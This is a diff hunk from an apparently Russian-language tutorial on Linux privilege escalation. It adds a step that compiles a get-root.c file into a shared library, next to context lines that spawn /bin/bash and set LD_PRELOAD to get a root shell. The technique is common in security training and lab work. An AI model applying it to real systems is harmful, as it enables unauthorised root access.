@@ -278,6 +278,12 @@ system("/bin/bash");
 }" > get-root.c
 ```
 
+Компилируем файл:
+
+```bash
+gcc -fPIC -shared -o get-root.so get-root.c -nostartfiles
+```
+
 А теперь меняем параметр `LD_PRELOAD`:
 
 ```bash
